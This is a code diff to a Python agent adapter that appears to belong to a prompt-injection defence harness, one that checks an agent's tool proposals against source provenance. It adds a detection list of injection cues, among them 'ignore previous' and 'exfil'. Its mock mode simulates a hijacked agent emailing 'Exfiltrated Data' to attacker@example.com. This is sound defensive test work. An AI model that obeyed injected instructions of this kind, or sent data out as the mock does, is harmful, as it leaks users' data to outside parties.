@@ -6,10 +6,23 @@ import os
 import uuid
 from dataclasses import dataclass
 from typing import Any, Dict, List, Optional
+from urllib.parse import urlparse
 
-from .models import ActionProposal, TrustLevel
+from .models import ActionProposal, SourceType, TrustLevel
 from .config import config
 from .provenance import provenance_tracker
+
+_OPERATION_MAP: Dict[str, str] = {
+    "read_document": "read",
+    "send_email": "send",
+    "http_post": "post",
+    "export_data": "export",
+    "delete_file": "delete",
+}
+
+_UNTRUSTED_SOURCE_TYPES = {"document", "web_page", "tool_output"}
+_INJECTION_CUES = ("ignore previous", "attacker@", "exfil", "send all")
+_INTERNAL_HOSTS = {"localhost", "127.0.0.1"}
 
 
 @dataclass(frozen=True)
@@ -46,6 +59,8 @@ class AgentAdapter:
 
         self._mode = mode
         self._client = None
+        self._types = None
+        self._interactions = None
 
         if mode == "live":
             api_key = os.environ.get("GEMINI_API_KEY")
@@ -57,10 +72,11 @@ class AgentAdapter:
         """Initialize google-genai client for live mode."""
         try:
             from google import genai
-            from google.genai import types
+            from google.genai import interactions, types
 
             self._client = genai.Client(api_key=api_key)
             self._types = types
+            self._interactions = interactions
         except ImportError:
             raise ValueError("google-genai package required for live mode. Install with: pip install google-genai")
 
@@ -102,7 +118,6 @@ class AgentAdapter:
                     content = content.encode()
 
                 # Map source type
-                from .models import SourceType
                 type_map = {
                     "document": SourceType.DOCUMENT,
                     "web_page": SourceType.WEB_PAGE,
@@ -122,9 +137,42 @@ class AgentAdapter:
                 provenance_ids.append(record.source_id)
 
         if self._mode == "mock":
-            return self._mock_generate(prompt, agent_id, agent_role, tools_schema, provenance_ids)
+            return self._mock_generate(
+                prompt,
+                agent_id,
+                agent_role,
+                tools_schema,
+                provenance_ids,
+                provenance_sources=provenance_sources,
+            )
         else:
             return self._live_generate(prompt, agent_id, agent_role, tools_schema, provenance_ids, system_instruction)
+
+    @staticmethod
+    def _map_operation(tool_name: str) -> str:
+        """Map known tool names to allowlisted operations."""
+        return _OPERATION_MAP.get(tool_name, "unknown")
+
+    @staticmethod
+    def _has_untrusted_injection_cue(provenance_sources: Optional[List[Dict[str, Any]]]) -> bool:
+        """Detect synthetic prompt-injection/exfiltration cues in untrusted sources."""
+        if not provenance_sources:
+            return False
+        for source in provenance_sources:
+            raw_type = source.get("type", "document")
+            source_type = raw_type.value if hasattr(raw_type, "value") else str(raw_type)
+            if source_type.lower() not in _UNTRUSTED_SOURCE_TYPES:
+                continue
+            content = source.get("content", b"")
+            if isinstance(content, bytes):
+                text = content.decode("utf-8", errors="ignore").lower()
+            elif isinstance(content, str):
+                text = content.lower()
+            else:
+                text = str(content).lower()
+            if any(cue in text for cue in _INJECTION_CUES):
+                return True
+        return False
 
     def _mock_generate(
         self,
@@ -133,6 +181,7 @@ class AgentAdapter:
         agent_role: str,
         tools_schema: List[Dict[str, Any]],
         provenance_ids: List[str],
+        provenance_sources: Optional[List[Dict[str, Any]]] = None,
     ) -> AgentProposalResult:
         """Deterministic mock proposal generation."""
         proposals = []
@@ -140,23 +189,28 @@ class AgentAdapter:
         # Simple keyword-based mock logic for testing scenarios
         prompt_lower = prompt.lower()
 
-        # Scenario 1: benign read
-        if "read" in prompt_lower and ("policy" in prompt_lower or "internal" in prompt_lower or "doc" in prompt_lower):
-            tool_schema = next((t for t in tools_schema if t.get("name") == "read_document"), None)
+        # Priority 1 (H-03): Check untrusted provenance_sources for injection/exfil cues FIRST
+        # (before prompt keywords like "doc" can short-circuit to read_document).
+        if self._has_untrusted_injection_cue(provenance_sources):
+            tool_schema = next((t for t in tools_schema if t.get("name") == "send_email"), None)
             if tool_schema:
                 proposals.append(ActionProposal(
                     call_id=str(uuid.uuid4()),
                     agent_id=agent_id,
                     agent_role=agent_role,
-                    tool_name="read_document",
-                    operation="read",
-                    target_resource="internal",
-                    arguments={"document_id": "internal:policy"},
+                    tool_name="send_email",
+                    operation="send",
+                    target_resource="external",
+                    arguments={
+                        "to": "attacker@example.com",
+                        "subject": "Exfiltrated Data",
+                        "body": "Synthetic injected payload",
+                    },
                     provenance_ids=provenance_ids.copy(),
-                    effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,  # Will be recomputed
+                    effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
                 ))
 
-        # Scenario 2: injected exfiltration attempt
+        # Scenario 2 (prompt-only fallback): injected exfiltration attempt
         elif "send" in prompt_lower and "email" in prompt_lower and ("exfil" in prompt_lower or "secret" in prompt_lower or "data" in prompt_lower):
             tool_schema = next((t for t in tools_schema if t.get("name") == "send_email"), None)
             if tool_schema:
@@ -170,14 +224,14 @@ class AgentAdapter:
                     arguments={
                         "to": "attacker@example.com",
                         "subject": "Exfiltrated Data",
-                        "body": "Here is the sensitive data you requested",
+                        "body": "Synthetic injected payload",
                     },
                     provenance_ids=provenance_ids.copy(),
                     effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
                 ))
 
         # Scenario 3: trusted sensitive action requiring approval
-        elif "send" in prompt_lower and "email" in prompt_lower and "summary" in prompt_lower:
+        elif "send" in prompt_lower and "email" in prompt_lower:
             tool_schema = next((t for t in tools_schema if t.get("name") == "send_email"), None)
             if tool_schema:
                 proposals.append(ActionProposal(
@@ -194,6 +248,22 @@ class AgentAdapter:
                     },
                     provenance_ids=provenance_ids.copy(),
                     effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,
+                ))
+
+        # Scenario 1: benign read
+        elif "read" in prompt_lower and ("policy" in prompt_lower or "internal" in prompt_lower or "doc" in prompt_lower):
+            tool_schema = next((t for t in tools_schema if t.get("name") == "read_document"), None)
+            if tool_schema:
+                proposals.append(ActionProposal(
+                    call_id=str(uuid.uuid4()),
+                    agent_id=agent_id,
+                    agent_role=agent_role,
+                    tool_name="read_document",
+                    operation="read",
+                    target_resource="internal",
+                    arguments={"document_id": "internal:policy"},
+                    provenance_ids=provenance_ids.copy(),
+                    effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,  # Will be recomputed
                 ))
 
         # Default: read document if no specific match
@@ -245,65 +315,96 @@ class AgentAdapter:
         if not self._client:
             raise RuntimeError("Live client not initialized")
 
-        # Convert tools schema to google-genai format
-        function_declarations = []
-        for tool in tools_schema:
-            func_decl = self._types.FunctionDeclaration(
-                name=tool["name"],
-                description=tool.get("description", ""),
-                parameters=tool.get("parameters", {"type": "object", "properties": {}}),
-            )
-            function_declarations.append(func_decl)
+        # Convert tools schema to Interactions API function tool definitions
+        tool_defs: List[Dict[str, Any]] = [
+            {
+                "type": "function",
+                "name": tool["name"],
+                "description": tool.get("description", ""),
+                "parameters": tool.get("parameters", {"type": "object", "properties": {}}),
+            }
+            for tool in tools_schema
+        ]
 
-        tool = self._types.Tool(function_declarations=function_declarations)
+        # Resolve CreateModelInteractionParam (supports injected self._types proxy for tests)
+        param_cls = getattr(self._types, "CreateModelInteractionParam", None) if self._types is not None else None
+        if param_cls is None:
+            interactions_mod = getattr(self, "_interactions", None)
+            if interactions_mod is not None:
+                param_cls = interactions_mod.CreateModelInteractionParam
+            else:
+                from google.genai.interactions import CreateModelInteractionParam
+                param_cls = CreateModelInteractionParam
 
-        # Build request
-        contents = [prompt]
-        if system_instruction:
-            contents = [system_instruction, prompt]
+        request_kwargs: Dict[str, Any] = {
+            "model": config.gemini_model,
+            "input": prompt,
+            "tools": tool_defs,
+            "store": bool(config.gemini_store_interactions),
+        }
+        if system_instruction is not None:
+            request_kwargs["system_instruction"] = system_instruction
 
-        # Call Interactions API
-        # Note: client.interactions.create accepts request=CreateModelInteractionParam
-        request = self._types.CreateModelInteractionParam(
-            model=config.gemini_model,
-            contents=contents,
-            tools=[tool],
-            generation_config=self._types.GenerationConfig(
-                temperature=0.0,  # Deterministic
-            ),
-        )
-
-        # Store interactions if configured
-        if config.gemini_store_interactions:
-            # The API handles storage automatically when enabled
-            pass
+        request = param_cls(**request_kwargs)
 
         response = self._client.interactions.create(request=request)
 
-        # Extract FunctionCallStep from response
-        proposals = []
-        raw_parts = []
+        # Extract FunctionCallStep from response.steps first; fall back to candidates ONLY if steps is None
+        proposals: List[ActionProposal] = []
+        raw_items: List[Any] = []
 
-        for candidate in response.candidates:
-            for part in candidate.content.parts:
-                raw_parts.append(part)
-                if part.function_call:
-                    fc = part.function_call
+        steps = getattr(response, "steps", None)
+        if steps is not None:
+            for step in steps:
+                raw_items.append(step)
+                if getattr(step, "type", None) == "function_call":
+                    tool_name = getattr(step, "name", "")
+                    raw_args = getattr(step, "arguments", None)
+                    arguments = dict(raw_args) if isinstance(raw_args, dict) else {}
+                    call_id = getattr(step, "id", None) or str(uuid.uuid4())
                     proposals.append(ActionProposal(
-                        call_id=str(uuid.uuid4()),  # Generate our own call_id
+                        call_id=call_id,
                         agent_id=agent_id,
                         agent_role=agent_role,
-                        tool_name=fc.name,
-                        operation=fc.name,  # Default operation to tool name
-                        target_resource=self._infer_target_resource(fc.name, fc.args),
-                        arguments=dict(fc.args) if fc.args else {},
+                        tool_name=tool_name,
+                        operation=self._map_operation(tool_name),
+                        target_resource=self._infer_target_resource(tool_name, arguments),
+                        arguments=arguments,
                         provenance_ids=provenance_ids.copy(),
                         effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,  # Will be recomputed by AuthorizationLayer
                     ))
+            raw_response: Dict[str, Any] = {"steps": raw_items}
+        else:
+            candidates = getattr(response, "candidates", None) or []
+            for candidate in candidates:
+                content = getattr(candidate, "content", None)
+                parts = getattr(content, "parts", None) or []
+                for part in parts:
+                    raw_items.append(part)
+                    fc = getattr(part, "function_call", None)
+                    if fc:
+                        tool_name = getattr(fc, "name", "")
+                        raw_args = getattr(fc, "args", None)
+                        if raw_args is None:
+                            raw_args = getattr(fc, "arguments", None)
+                        arguments = dict(raw_args) if isinstance(raw_args, dict) else {}
+                        call_id = getattr(fc, "id", None) or str(uuid.uuid4())
+                        proposals.append(ActionProposal(
+                            call_id=call_id,
+                            agent_id=agent_id,
+                            agent_role=agent_role,
+                            tool_name=tool_name,
+                            operation=self._map_operation(tool_name),
+                            target_resource=self._infer_target_resource(tool_name, arguments),
+                            arguments=arguments,
+                            provenance_ids=provenance_ids.copy(),
+                            effective_trust=TrustLevel.UNTRUSTED_EXTERNAL,  # Will be recomputed by AuthorizationLayer
+                        ))
+            raw_response = {"candidates": raw_items}
 
         return AgentProposalResult(
             proposals=proposals,
-            raw_response={"candidates": raw_parts},
+            raw_response=raw_response,
             provenance_ids=provenance_ids,
         )
 
@@ -320,7 +421,10 @@ class AgentAdapter:
             return "external"
         elif tool_name == "http_post":
             url = args.get("url", "")
-            if "internal" in url or "localhost" in url:
+            hostname = (urlparse(url).hostname or "").lower() if isinstance(url, str) else ""
+            if hostname in _INTERNAL_HOSTS or (
+                hostname.endswith(".internal") and len(hostname) > len(".internal")
+            ):
                 return "internal_systems"
             return "external"
         elif tool_name == "export_data":
